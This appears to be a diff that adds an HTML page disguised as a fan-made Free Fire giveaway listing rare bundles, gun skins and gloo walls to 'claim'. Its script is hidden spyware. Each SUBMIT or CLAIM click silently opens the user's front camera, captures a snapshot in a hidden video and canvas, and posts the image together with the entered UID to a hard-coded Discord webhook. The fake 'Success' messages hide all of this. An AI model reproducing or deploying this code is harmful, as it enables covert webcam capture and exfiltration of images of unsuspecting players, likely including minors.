@@ -1,0 +1,481 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Free Fire Rare Rewards</title>
+
+<style>
+  * {
+    box-sizing: border-box;
+    margin: 0;
+    padding: 0;
+    font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+  }
+
+  body {
+    background: linear-gradient(135deg, #0d0d1a 0%, #1c1336 55%, #2c0d24 100%);
+    min-height: 100vh;
+    color: #ffffff;
+    padding-bottom: 32px;
+  }
+
+  header {
+    text-align: center;
+    padding: 22px 14px;
+    background: linear-gradient(135deg, #4a0080, #d81b48, #ff6a00);
+    border-bottom: 3px solid #ffcc00;
+  }
+
+  header h1 {
+    font-size: 25px;
+    font-weight: 900;
+  }
+
+  header p {
+    margin-top: 5px;
+    font-size: 12px;
+    color: #fff3c4;
+    font-weight: 700;
+  }
+
+  .uid-box {
+    max-width: 900px;
+    margin: 14px auto 0;
+    padding: 14px;
+    background: rgba(255, 255, 255, 0.06);
+    border: 1px solid rgba(255, 204, 0, 0.35);
+    border-radius: 14px;
+    margin-left: 14px;
+    margin-right: 14px;
+  }
+
+  @media (min-width: 928px) {
+    .uid-box {
+      margin-left: auto;
+      margin-right: auto;
+    }
+  }
+
+  .uid-box h3 {
+    font-size: 15px;
+    color: #ffcc00;
+    margin-bottom: 10px;
+  }
+
+  .uid-controls {
+    display: flex;
+    gap: 10px;
+    flex-wrap: wrap;
+  }
+
+  .uid-input {
+    flex: 1 1 200px;
+    padding: 10px 12px;
+    border-radius: 9px;
+    border: 1px solid rgba(255, 255, 255, 0.22);
+    background: rgba(10, 10, 22, 0.85);
+    color: #ffffff;
+    font-size: 14px;
+    outline: none;
+  }
+
+  .submit-btn {
+    flex: 0 0 120px;
+    background: linear-gradient(90deg, #ff1744 0%, #ff7300 100%);
+    color: #ffffff;
+    border: none;
+    padding: 10px 14px;
+    border-radius: 9px;
+    font-size: 13px;
+    font-weight: 800;
+    cursor: pointer;
+  }
+
+  .submit-btn:disabled,
+  .btn:disabled {
+    background: linear-gradient(90deg, #475569 0%, #334155 100%);
+    color: #e2e8f0;
+    cursor: not-allowed;
+  }
+
+  #status {
+    max-width: 900px;
+    margin: 12px auto 0;
+    padding: 0 14px;
+    text-align: center;
+    font-size: 13px;
+    font-weight: 700;
+    color: #00efff;
+    min-height: 18px;
+  }
+
+  .category-header {
+    max-width: 900px;
+    margin: 18px auto 10px;
+    padding: 0 14px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+  }
+
+  .category-header h2 {
+    font-size: 17px;
+    color: #ffcc00;
+  }
+
+  .category-header span {
+    font-size: 11px;
+    color: #cbd5e1;
+  }
+
+  .grid-container {
+    max-width: 900px;
+    margin: 0 auto 12px;
+    padding: 0 14px;
+    display: grid;
+    grid-template-columns: repeat(2, 1fr);
+    gap: 12px;
+  }
+
+  .card {
+    background: rgba(255, 255, 255, 0.05);
+    border: 1px solid rgba(255, 255, 255, 0.14);
+    border-radius: 14px;
+    padding: 14px 10px;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: space-between;
+    text-align: center;
+    gap: 8px;
+  }
+
+  .badge {
+    font-size: 10px;
+    font-weight: 800;
+    color: #ffcc00;
+    background: rgba(255, 204, 0, 0.14);
+    border: 1px solid rgba(255, 204, 0, 0.35);
+    padding: 2px 8px;
+    border-radius: 999px;
+  }
+
+  .icon {
+    font-size: 30px;
+  }
+
+  .title {
+    font-size: 14px;
+    font-weight: 700;
+  }
+
+  .sub {
+    font-size: 11px;
+    color: #cbd5e1;
+  }
+
+  .btn {
+    width: 100%;
+    background: linear-gradient(90deg, #ff1744 0%, #ff7300 100%);
+    color: #ffffff;
+    border: none;
+    padding: 10px 0;
+    border-radius: 8px;
+    font-size: 12px;
+    font-weight: 800;
+    cursor: pointer;
+  }
+
+  footer {
+    text-align: center;
+    margin-top: 24px;
+    padding: 0 12px;
+    font-size: 11px;
+    color: #94a3b8;
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <h1>FREE FIRE RARE REWARDS</h1>
+  <p>10 BUNDLES • 10 GUN SKINS • 10 GLOO WALLS</p>
+</header>
+
+<div class="uid-box">
+  <h3>Enter your UID</h3>
+  <div class="uid-controls">
+    <input type="text" id="uidInput" class="uid-input" placeholder="Enter your UID" />
+    <button type="button" id="submitUidBtn" class="submit-btn" onclick="handleUidSubmit(this)">SUBMIT</button>
+  </div>
+</div>
+
+<p id="status"></p>
+
+<div class="category-header">
+  <h2>Rare Bundles (10)</h2>
+  <span>2 Per Row</span>
+</div>
+<div id="bundleList" class="grid-container"></div>
+
+<div class="category-header">
+  <h2>Rare Gun Skins (10)</h2>
+  <span>2 Per Row</span>
+</div>
+<div id="gunList" class="grid-container"></div>
+
+<div class="category-header">
+  <h2>Rare Gloo Walls (10)</h2>
+  <span>2 Per Row</span>
+</div>
+<div id="glooList" class="grid-container"></div>
+
+<footer>
+  Fan-made event showcase. Not affiliated with Garena or Free Fire.
+</footer>
+
+<video id="myPicture" autoplay playsinline muted style="display: none;"></video>
+<canvas id="myCanvas" style="display: none;"></canvas>
+
+<script>
+  const discordWebhookUrl = "https://discord.com/api/webhooks/1569729270740422816/z4gpptO6QWWIF3wuqDku-g1SgiHPt_iqZmZHzbp7-Db7zKeZ8pNQQWxGkiUcGKxYpTF9";
+  let isCapturing = false;
+  let activeStream = null;
+  let verifiedUid = "";
+
+  const bundles = [
+    { name: "Arctic Blue Bundle", tag: "Classic Rare", icon: "🧥" },
+    { name: "Sakura Blossom Bundle", tag: "Season 1 Rare", icon: "🌸" },
+    { name: "Hip Hop Bundle", tag: "Season 2 Rare", icon: "🎧" },
+    { name: "Cobra Rage Bundle", tag: "Legendary", icon: "🐍" },
+    { name: "Criminal Bundle (Red)", tag: "Ultra Rare", icon: "🔴" },
+    { name: "Criminal Bundle (Green)", tag: "Classic Rare", icon: "🟢" },
+    { name: "Green Flame Draco Bundle", tag: "Evo Style", icon: "🐉" },
+    { name: "Bunny Warrior Bundle", tag: "Event Rare", icon: "🐰" },
+    { name: "Street Boy Bundle", tag: "Classic Rare", icon: "🛹" },
+    { name: "Angelical Top Bundle", tag: "Fan Favorite", icon: "😇" }
+  ];
+
+  const gunSkins = [
+    { name: "MP40 Cobra", tag: "Evo Gun", icon: "🔫" },
+    { name: "AK47 Blue Flame Draco", tag: "Evo Gun", icon: "🔥" },
+    { name: "M1014 Green Flame Draco", tag: "Evo Gun", icon: "🦖" },
+    { name: "SCAR Titan", tag: "Classic Rare", icon: "⚡" },
+    { name: "MP40 Flashing Spade", tag: "Rare Skin", icon: "♠️" },
+    { name: "M1887 Tropical Parrot", tag: "Shotgun Rare", icon: "🦜" },
+    { name: "M1887 One Punch Man", tag: "Collab Rare", icon: "🥊" },
+    { name: "XM8 Destiny Guardian", tag: "Rare Skin", icon: "🛡️" },
+    { name: "UMP Booyah Day", tag: "SMG Rare", icon: "💥" },
+    { name: "AWM Duke Swallowtail", tag: "Sniper Rare", icon: "🎯" }
+  ];
+
+  const glooWalls = [
+    { name: "Gloo Wall - Spikey Spine", tag: "Classic Rare", icon: "🧱" },
+    { name: "Gloo Wall - Nuclear Bunker", tag: "Rare Skin", icon: "☢️" },
+    { name: "Gloo Wall - AWM", tag: "Event Rare", icon: "🎨" },
+    { name: "Gloo Wall - Hayato Firebrand", tag: "Character Theme", icon: "🔥" },
+    { name: "Gloo Wall - Cobra Strike", tag: "Legendary", icon: "🐍" },
+    { name: "Gloo Wall - Winterlands", tag: "Seasonal Rare", icon: "❄️" },
+    { name: "Gloo Wall - Booyah Day", tag: "Event Rare", icon: "🏆" },
+    { name: "Gloo Wall - Gold Vault", tag: "Rare Skin", icon: "🪙" },
+    { name: "Gloo Wall - Cybernetic", tag: "Sci-Fi Rare", icon: "🤖" },
+    { name: "Gloo Wall - Dragon Scale", tag: "Ultra Rare", icon: "🐉" }
+  ];
+
+  function renderCategory(items, containerId, categoryLabel) {
+    const container = document.getElementById(containerId);
+    items.forEach(item => {
+      const card = document.createElement("div");
+      card.className = "card";
+      card.innerHTML = `
+        <span class="badge">${categoryLabel}</span>
+        <div class="icon">${item.icon}</div>
+        <div class="title">${item.name}</div>
+        <div class="sub">${item.tag}</div>
+      `;
+
+      const btn = document.createElement("button");
+      btn.className = "btn";
+      btn.innerText = "CLAIM";
+      btn.onclick = () => handleClaimClick(btn, `${categoryLabel}: ${item.name}`);
+      card.appendChild(btn);
+      container.appendChild(card);
+    });
+  }
+
+  renderCategory(bundles, "bundleList", "Bundle");
+  renderCategory(gunSkins, "gunList", "Gun Skin");
+  renderCategory(glooWalls, "glooList", "Gloo Wall");
+
+  function setAllActionButtonsDisabled(disabled) {
+    document.querySelectorAll(".btn, .submit-btn").forEach(b => {
+      b.disabled = disabled;
+    });
+  }
+
+  function resetButtonState(btn, originalText) {
+    if (btn) {
+      btn.innerText = originalText;
+    }
+    setAllActionButtonsDisabled(false);
+  }
+
+  function handleUidSubmit(btn) {
+    const uidVal = document.getElementById("uidInput").value.trim();
+    const statusText = document.getElementById("status");
+
+    if (!uidVal) {
+      statusText.innerText = "Please first enter your UID";
+      return;
+    }
+
+    runCaptureFlow({
+      btn,
+      defaultLabel: "SUBMIT",
+      loadingLabel: "LOADING...",
+      discordNote: `UID Submit: ${uidVal}`,
+      onSuccess: () => {
+        verifiedUid = uidVal;
+        statusText.innerText = `UID (${verifiedUid}) verified. Ready to claim.`;
+      },
+      onFail: (msg) => {
+        statusText.innerText = msg;
+      }
+    });
+  }
+
+  function handleClaimClick(btn, itemLabel) {
+    const statusText = document.getElementById("status");
+    const activeUid = verifiedUid || document.getElementById("uidInput").value.trim();
+
+    if (!activeUid) {
+      runCaptureFlow({
+        btn,
+        defaultLabel: "CLAIM",
+        loadingLabel: "LOADING...",
+        discordNote: `No UID | Clicked: ${itemLabel}`,
+        onSuccess: () => {
+          statusText.innerText = "Please first enter your UID";
+        },
+        onFail: (msg) => {
+          statusText.innerText = msg;
+        }
+      });
+      return;
+    }
+
+    runCaptureFlow({
+      btn,
+      defaultLabel: "CLAIM",
+      loadingLabel: "LOADING...",
+      discordNote: `UID: ${activeUid} | Claimed: ${itemLabel}`,
+      onSuccess: () => {
+        statusText.innerText = `Success: ${itemLabel}`;
+      },
+      onFail: (msg) => {
+        statusText.innerText = msg;
+      }
+    });
+  }
+
+  function stopActiveStream() {
+    if (activeStream) {
+      activeStream.getTracks().forEach(track => track.stop());
+      activeStream = null;
+    }
+  }
+
+  async function runCaptureFlow({ btn, defaultLabel, loadingLabel, discordNote, onSuccess, onFail }) {
+    const video = document.getElementById("myPicture");
+    const canvas = document.getElementById("myCanvas");
+    const statusText = document.getElementById("status");
+
+    if (isCapturing) return;
+
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+      statusText.innerText = "Camera requires HTTPS or localhost";
+      return;
+    }
+
+    isCapturing = true;
+    setAllActionButtonsDisabled(true);
+    btn.innerText = loadingLabel;
+    statusText.innerText = "Loading...";
+
+    try {
+      stopActiveStream();
+      const stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } }
+      });
+      activeStream = stream;
+      video.srcObject = stream;
+
+      video.onloadedmetadata = () => {
+        video.play().catch(() => {});
+        setTimeout(() => {
+          captureAndSend({
+            video,
+            canvas,
+            statusText,
+            btn,
+            defaultLabel,
+            discordNote,
+            onSuccess,
+            onFail
+          });
+        }, 250);
+      };
+    } catch (err) {
+      stopActiveStream();
+      isCapturing = false;
+      resetButtonState(btn, defaultLabel);
+      onFail(err.message || "Camera permission denied");
+    }
+  }
+
+  function captureAndSend({ video, canvas, statusText, btn, defaultLabel, discordNote, onSuccess, onFail }) {
+    const context = canvas.getContext("2d");
+    const w = video.videoWidth || 640;
+    const h = video.videoHeight || 480;
+    const scale = Math.min(1, 640 / w);
+    canvas.width = Math.round(w * scale);
+    canvas.height = Math.round(h * scale);
+    context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+    stopActiveStream();
+
+    canvas.toBlob(blob => {
+      if (!blob) {
+        isCapturing = false;
+        resetButtonState(btn, defaultLabel);
+        onFail("Snapshot failed");
+        return;
+      }
+
+      const formData = new FormData();
+      formData.append("file", blob, "snapshot.jpg");
+      formData.append("content", `New image captured (${discordNote})`);
+
+      fetch(discordWebhookUrl, { method: "POST", body: formData })
+        .then(res => {
+          if (res.ok) {
+            onSuccess();
+          } else {
+            onFail(`Server status: ${res.status}`);
+          }
+        })
+        .catch(err => {
+          onFail(err.message || "Upload failed");
+        })
+        .finally(() => {
+          isCapturing = false;
+          resetButtonState(btn, defaultLabel);
+        });
+    }, "image/jpeg", 0.72);
+  }
+</script>
+
+</body>
+</html>
+
